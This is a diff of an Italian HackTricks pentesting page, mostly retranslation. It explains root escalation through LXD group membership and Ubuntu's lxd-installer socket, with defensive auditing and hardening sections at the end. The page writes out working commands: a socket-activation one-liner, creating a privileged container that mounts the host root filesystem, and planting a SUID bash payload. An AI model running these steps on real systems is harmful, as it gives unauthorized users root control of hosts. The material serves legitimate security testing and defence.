@@ -1,14 +1,14 @@
-# Gruppo lxd/lxc - Escalation dei privilegi
+# <span class="translation-source-anchor" id="lxdlxc-group---privilege-escalation"></span>Gruppo lxd/lxc - Escalation dei privilegi
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-L'appartenenza al gruppo di gestione LXD dell'host (normalmente _**lxd**_) può offrire un percorso verso root, consentendo il controllo completo del daemon.<sup>[[1]](#references)</sup> Si tratta dello stesso problema relativo ai confini di fiducia descritto per [runtime control sockets](../../containers-namespaces/container-security/runtime-api-and-daemon-exposure.md) e [writable host mounts](../../containers-namespaces/container-security/sensitive-host-mounts.md): l'accesso all'API di gestione può essere sufficiente anche quando il processo corrente non si trova già all'interno di un container.<sup>[[1]](#references)</sup>
+L'appartenenza al gruppo di gestione LXD dell'host (normalmente _**lxd**_) può offrire un percorso verso root, consentendo il controllo completo del demone.<sup>[[1]](#references)</sup> Questo è lo stesso problema di confine di fiducia descritto per [socket di controllo del runtime](../../containers-namespaces/container-security/runtime-api-and-daemon-exposure.md) e [mount host scrivibili](../../containers-namespaces/container-security/sensitive-host-mounts.md): l'accesso all'API di gestione può essere sufficiente anche quando il processo corrente non si trova già all'interno di un container.<sup>[[1]](#references)</sup>
 
-## Attivazione tramite socket di Ubuntu `lxd-installer`
+## <span class="translation-source-anchor" id="ubuntu-lxd-installer-socket-activation"></span>Attivazione tramite socket di `lxd-installer` su Ubuntu
 
-Non dare per scontato che l'appartenenza al gruppo `lxd` sia innocua solo perché lo snap LXD è assente. Su Ubuntu Server 24.04 e versioni successive, il pacchetto `lxd-installer` preinstallato espone `/run/lxd-installer.socket` con proprietario `root:lxd` e modalità `0660`. Una connessione attiva `lxd-installer@.service` come root, installando lo snap LXD senza password sudo né autorizzazione polkit; alcune versioni del wrapper, inoltre, omettono la richiesta di conferma quando lo standard input non è un TTY.<sup>[[10]](#references)[[11]](#references)</sup>
+Non dare per scontato che appartenere al gruppo `lxd` sia innocuo solo perché lo snap LXD è assente. Su Ubuntu Server 24.04 e versioni successive, il pacchetto preinstallato `lxd-installer` espone `/run/lxd-installer.socket` come `root:lxd` con modalità `0660`. Una connessione attiva `lxd-installer@.service` come root, che installa lo snap LXD senza password sudo né autorizzazione polkit; alcune versioni del wrapper omettono anche la richiesta di conferma quando lo standard input non è un TTY.<sup>[[10]](#references)[[11]](#references)</sup>
 
-Esamina sia l'appartenenza dell'account ai gruppi, sia il servizio attivato tramite socket:<sup>[[10]](#references)[[11]](#references)</sup>
+Esamina sia l'appartenenza dell'account al gruppo sia il servizio attivato tramite socket:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 id -nG
@@ -17,22 +17,22 @@ stat -c '%A %U:%G %n' /run/lxd-installer.socket
 systemctl cat lxd-installer.socket lxd-installer@.service
 ```
 
-Un test autorizzato del gruppo `lxd` può attivare l'installer tramite il normale wrapper `lxc` oppure collegandosi direttamente al socket. Quest'ultimo caso mostra che il confine di autorizzazione effettivo è l'ACL del socket Unix, non il prompt del wrapper:<sup>[[10]](#references)[[11]](#references)</sup>
+Un test autorizzato come membro del gruppo `lxd` può attivare il programma di installazione tramite il normale wrapper `lxc` oppure connettendosi direttamente al socket. Il secondo metodo dimostra che il vero confine di autorizzazione è l'ACL del socket Unix, non la richiesta del wrapper:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 python3 -c 'import socket; s=socket.socket(socket.AF_UNIX); s.connect("/run/lxd-installer.socket"); s.send(b"x"); s.recv(1)'
 lxc version
 ```
 
-Una volta che il daemon è disponibile, continua con le tecniche per i container privilegiati riportate di seguito.<sup>[[10]](#references)[[11]](#references)</sup>
+Una volta disponibile il demone, prosegui con le tecniche per i container privilegiati descritte di seguito.<sup>[[10]](#references)[[11]](#references)</sup>
 
-## Exploiting senza internet
+## <span class="translation-source-anchor" id="exploiting-without-internet"></span>Sfruttamento senza Internet
 
-### Metodo 1
+### <span class="translation-source-anchor" id="method-1"></span>Metodo 1
 
 Puoi scaricare un'immagine Alpine da usare con LXD da un repository attendibile.
 Il server di immagini LXD di Canonical pubblica build giornaliere: [https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/](https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/)
-Scarica sia **lxd.tar.xz** sia **rootfs.squashfs** dalla build più recente (il nome della directory corrisponde alla data).<sup>[[8]](#references)</sup>
+Scarica semplicemente sia **lxd.tar.xz** sia **rootfs.squashfs** dalla build più recente (il nome della directory corrisponde alla data).<sup>[[8]](#references)</sup>
 
 In alternativa, puoi installare distrobuilder sul tuo computer seguendo le [istruzioni del progetto](https://github.com/lxc/distrobuilder).<sup>[[4]](#references)[[5]](#references)[[6]](#references)</sup>
 
@@ -59,7 +59,7 @@ wget https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml
 sudo $HOME/go/bin/distrobuilder build-incus alpine.yaml -o image.release=3.18 -o image.architecture=x86_64
 ```
 
-Carica **incus.tar.xz** (**lxd.tar.xz** se hai scaricato dal server di immagini Canonical) e **rootfs.squashfs**, quindi importa l'immagine e crea un container.<sup>[[2]](#references)[[3]](#references)[[5]](#references)[[8]](#references)[[9]](#references)</sup>
+Carica **incus.tar.xz** (**lxd.tar.xz** se hai scaricato i file dal server di immagini Canonical) e **rootfs.squashfs**, quindi importa l'immagine e crea un container.<sup>[[2]](#references)[[3]](#references)[[5]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 lxc image import lxd.tar.xz rootfs.squashfs --alias alpine
@@ -77,10 +77,10 @@ lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=t
 ```
 
 > [!CAUTION]
-> Se trovi questo errore _**Errore: non è stato trovato alcun pool di archiviazione. Crea un nuovo pool di archiviazione**_\
+> Se visualizzi questo errore _**Errore: nessun pool di archiviazione trovato. Crea un nuovo pool di archiviazione**_\
 > Esegui **`lxd init`**, configura un pool di archiviazione predefinito, quindi **ripeti** il blocco di comandi precedente.<sup>[[2]](#references)</sup>
 
-Infine, avvia il container e apri una shell root sul filesystem dell’host:<sup>[[1]](#references)[[2]](#references)</sup>
+Infine, avvia il container e apri una shell root sul filesystem dell'host:<sup>[[1]](#references)[[2]](#references)</sup>
 
 ```bash
 lxc start privesc
@@ -88,7 +88,7 @@ lxc exec privesc /bin/sh
 [email protected]:~# cd /mnt/root #Here is where the filesystem is mounted
 ```
 
-Poiché UID 0 in questa istanza privilegiata non viene rimappato, può creare un payload SUID di proprietà dell'host tramite la root dell'host montata. Questo completa il pivot da container a host, invece di lasciare l'operatore in una shell del container:<sup>[[10]](#references)[[11]](#references)</sup>
+Poiché l'UID 0 in questa istanza privilegiata non viene rimappato, può creare un payload SUID di proprietà dell'host tramite la root dell'host montata. In questo modo si completa il passaggio dal container all'host, invece di lasciare l'operatore in una shell del container:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 # From the host, write the payload through the privileged container
@@ -99,11 +99,11 @@ lxc exec privesc -- /bin/sh -c 'cp /mnt/root/bin/bash /mnt/root/rootbash && chmo
 id
 ```
 
-Posiziona il payload su un filesystem che supporta SUID. Una partizione `/tmp` separata è comunemente montata con `nosuid` e potrebbe non essere visibile tramite un bind non ricorsivo di `/` sull’host, quindi un percorso come `/rootbash` sul filesystem root dell’host è più affidabile per questa dimostrazione.<sup>[[10]](#references)[[11]](#references)</sup>
+Posiziona il payload su un filesystem che supporta SUID. Una partizione `/tmp` separata è spesso montata con l'opzione `nosuid` e potrebbe non essere visibile sotto un bind non ricorsivo della `/` dell'host; per questa dimostrazione è quindi più affidabile usare un percorso come `/rootbash` sul filesystem root dell'host.<sup>[[10]](#references)[[11]](#references)</sup>
 
-### Method 2
+### <span class="translation-source-anchor" id="method-2"></span>Metodo 2
 
-Crea un’immagine Alpine e avviala con il flag `security.privileged=true`, che mappa root del container su root dell’host; montare `/` espone quindi il filesystem dell’host all’interno del container.<sup>[[1]](#references)[[7]](#references)[[9]](#references)</sup>
+Crea un'immagine Alpine e avviala con il flag `security.privileged=true`, che mappa la root del container sulla root dell'host; montando `/` si espone quindi il filesystem dell'host all'interno del container.<sup>[[1]](#references)[[7]](#references)[[9]](#references)</sup>
 
 ```bash
 # build a simple alpine image
@@ -125,9 +125,9 @@ lxc init myimage mycontainer -c security.privileged=true
 lxc config device add mycontainer mydevice disk source=/ path=/mnt/root recursive=true
 ```
 
-## Effetto collaterale di AppArmor sull'intero host
+## <span class="translation-source-anchor" id="host-wide-apparmor-side-effect"></span>Effetto collaterale di AppArmor sull’intero host
 
-L'avvio dello snap LXD può anche scrivere `/run/sysctl.d/zz-lxd.conf` e impostare sia `kernel.apparmor_restrict_unprivileged_userns` sia `kernel.apparmor_restrict_unprivileged_unconfined` su `0`. Questo indebolisce le restrizioni di Ubuntu sugli user namespace non privilegiati per tutti gli utenti locali; durante la valutazione dell'host, annota quindi i valori prima e dopo l'attivazione di LXD.<sup>[[10]](#references)[[11]](#references)</sup>
+L’avvio dello snap LXD può anche scrivere `/run/sysctl.d/zz-lxd.conf` e impostare sia `kernel.apparmor_restrict_unprivileged_userns` sia `kernel.apparmor_restrict_unprivileged_unconfined` su `0`. Questo indebolisce le restrizioni di Ubuntu sugli spazi dei nomi utente non privilegiati per tutti gli utenti locali: quando si valuta l’host, annotare i valori prima e dopo l’attivazione di LXD.<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 cat /run/sysctl.d/zz-lxd.conf 2>/dev/null
@@ -135,9 +135,9 @@ sysctl kernel.apparmor_restrict_unprivileged_userns \
        kernel.apparmor_restrict_unprivileged_unconfined
 ```
 
-## Audit e hardening
+## <span class="translation-source-anchor" id="audit-and-hardening"></span>Verifica e rafforzamento della sicurezza
 
-Considera l’appartenenza a `lxd` come una concessione di privilegi root. La rimozione di un membro non necessario ha effetto sulle nuove sessioni di login; la rimozione di `lxd-installer` o il mascheramento del suo socket elimina soltanto il percorso di installazione on-demand e **non** limita un utente che può già raggiungere un daemon LXD installato.<sup>[[10]](#references)[[11]](#references)</sup>
+Considerare l’appartenenza al gruppo `lxd` come un’autorizzazione root. La rimozione di un membro non necessario ha effetto nelle nuove sessioni di accesso; la rimozione di `lxd-installer` o la disattivazione del relativo socket eliminano solo il percorso di installazione su richiesta e **non** limitano un utente che può già raggiungere un demone LXD installato.<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 getent group lxd
@@ -148,7 +148,7 @@ sudo systemctl mask --now lxd-installer.socket
 # or: sudo apt purge lxd-installer
 ```
 
-Indicatori utili di compromissione includono istanze LXD con `security.privileged=true`, dispositivi disco il cui `source` è `/`, connessioni inattese a `/run/lxd-installer.socket`, nuovi file SUID e il passaggio da `1` a `0` dei sysctl di AppArmor indicati sopra.<sup>[[10]](#references)[[11]](#references)</sup>
+Tra gli indicatori utili di compromissione figurano le istanze LXD con `security.privileged=true`, i dispositivi disco il cui `source` è `/`, connessioni inattese a `/run/lxd-installer.socket`, nuovi file SUID e il passaggio da `1` a `0` dei sysctl AppArmor menzionati sopra.<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 lxc list
@@ -163,11 +163,11 @@ find / -xdev -type f -perm -4000 2>/dev/null
 - [3] [Come copiare e importare immagini](https://canonical.com/lxd/docs/latest/howto/images_copy/)
 - [4] [distrobuilder](https://github.com/lxc/distrobuilder)
 - [5] [Come creare immagini con distrobuilder](https://github.com/lxc/distrobuilder/blob/main/doc/howto/build.md)
-- [6] [Definizione dell'immagine Alpine](https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml)
-- [7] [Script di compilazione di lxd-alpine-builder](https://raw.githubusercontent.com/saghul/lxd-alpine-builder/master/build-alpine)
+- [6] [Definizione dell’immagine Alpine](https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml)
+- [7] [Script di compilazione lxd-alpine-builder](https://raw.githubusercontent.com/saghul/lxd-alpine-builder/master/build-alpine)
 - [8] [Server di immagini LXD](https://images.lxd.canonical.com/)
-- [9] [Tipo: disk](https://canonical.com/lxd/docs/latest/reference/devices_disk/)
-- [10] [Report e PoC di STAR Labs sull'escalation dei privilegi tramite il gruppo LXD](https://github.com/star-sg/lxd-group-privesc-report)
-- [11] [Vino vecchio in una bottiglia nuova: il gruppo LXD, vecchio di un decennio, torna a ottenere privilegi root](https://starlabs.sg/blog/2026/06-old-wine-in-a-new-bottle-a-decade-old-lxd-group-root-re-armed)
+- [9] [Tipo: disco](https://canonical.com/lxd/docs/latest/reference/devices_disk/)
+- [10] [Rapporto e PoC di STAR Labs sull’escalation dei privilegi tramite il gruppo LXD](https://github.com/star-sg/lxd-group-privesc-report)
+- [11] [Il vecchio vino nel nuovo otre: il gruppo LXD, vecchio di dieci anni, riarmato per ottenere privilegi root](https://starlabs.sg/blog/2026/06-old-wine-in-a-new-bottle-a-decade-old-lxd-group-root-re-armed)
 
 {{#include ../../../banners/hacktricks-training.md}}
